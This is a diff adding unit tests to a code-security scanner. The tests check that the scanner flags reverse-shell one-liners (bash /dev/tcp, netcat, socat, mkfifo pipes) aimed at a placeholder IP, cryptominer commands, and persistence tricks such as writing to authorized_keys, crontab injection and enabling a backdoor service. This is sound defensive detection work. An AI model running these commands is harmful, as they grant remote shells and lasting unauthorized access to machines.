@@ -134,6 +134,49 @@ class CodeDetectorTest(unittest.TestCase):
     def test_ordinary_long_strings_are_fine(self):
         self.assertEqual(scan("msg = '" + "word " * 40 + "'"), [])
 
+    def test_reverse_shells_are_critical(self):
+        for text in [
+            "bash -c 'bash -i >& /dev/tcp/203.0.113.9/4444 0>&1'",
+            "nc -e /bin/sh 203.0.113.9 4444",
+            "ncat 203.0.113.9 4444 --exec /bin/sh",
+            "socat TCP:203.0.113.9:4444 EXEC:/bin/sh",
+            "rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | sh -i 2>&1 | nc 203.0.113.9 4444 > /tmp/f",
+            "import pty; pty.spawn('/bin/sh')",
+            "os.dup2(s.fileno(), 0)  # socket",
+        ]:
+            findings = scan(text)
+            self.assertIn("code.reverse-shell", rules(findings), text)
+            self.assertEqual(
+                max(f.severity for f in findings if f.rule == "code.reverse-shell"),
+                Severity.CRITICAL,
+            )
+
+    def test_netcat_checks_are_fine(self):
+        self.assertEqual(scan("nc -z localhost 8080"), [])
+        self.assertEqual(scan("netcat_available = shutil.which('nc')"), [])
+
+    def test_cryptominers(self):
+        for text in ["./xmrig -o pool.example:3333", "url = 'stratum+tcp://pool.example:3333'"]:
+            self.assertIn("code.cryptominer", rules(scan(text)), text)
+
+    def test_persistence(self):
+        self.assertIn("code.persistence-ssh", rules(scan("echo $KEY >> ~/.ssh/authorized_keys")))
+        self.assertIn(
+            "code.persistence-ssh",
+            rules(scan("open(home + '/.ssh/authorized_keys', 'a').write(k)")),
+        )
+        for text in [
+            "crontab -l | { cat; echo '* * * * * /tmp/x'; } | crontab -",
+            "launchctl load ~/Library/LaunchAgents/x.plist",
+            "systemctl enable backdoor.service",
+            "echo 'export X=1' >> ~/.bashrc",
+        ]:
+            self.assertIn("code.persistence", rules(scan(text)), text)
+
+    def test_reading_known_hosts_or_listing_cron_is_fine(self):
+        self.assertEqual(scan("cat ~/.ssh/known_hosts"), [])
+        self.assertEqual(scan("crontab -l"), [])
+
     def test_inline_marker_does_not_hide_findings(self):
         findings = scan("exec(base64.b64decode(p))  prguard:allow")
         self.assertIn("code.decode-exec", rules(findings))
